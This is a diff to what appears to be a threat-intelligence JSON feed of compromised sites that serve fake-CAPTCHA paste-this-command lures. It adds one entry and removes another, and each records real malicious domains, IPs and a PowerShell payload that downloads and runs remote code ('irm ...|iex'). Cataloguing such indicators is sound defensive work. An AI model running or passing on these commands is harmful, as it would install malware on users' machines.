@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "www.krishnahaveli.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/351ad3c0234cb0f2"
+    ],
+    "IP": [
+      "185.129.138.90"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/351ad3c0234cb0f2"
+    ],
+    "ReportId": "cmxhgdjo901b80oml9tcgwh64",
+    "ScannedAt": "2026-12-10T11:07:37.893000+00:00"
+  },
+  {
     "UrlDomain": "sfevents.com",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -8131,31 +8150,5 @@
     ],
     "ReportId": "cmxen37xz06030omlgy2cl2ck",
     "ScannedAt": "2026-12-08T11:52:14.857000+00:00"
-  },
-  {
-    "UrlDomain": "mncconsulting.co.ke",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "57.128.52.136"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxelnih405ts0omlh53xfnp8",
-    "ScannedAt": "2026-12-08T11:12:02.428000+00:00"
   }
 ]
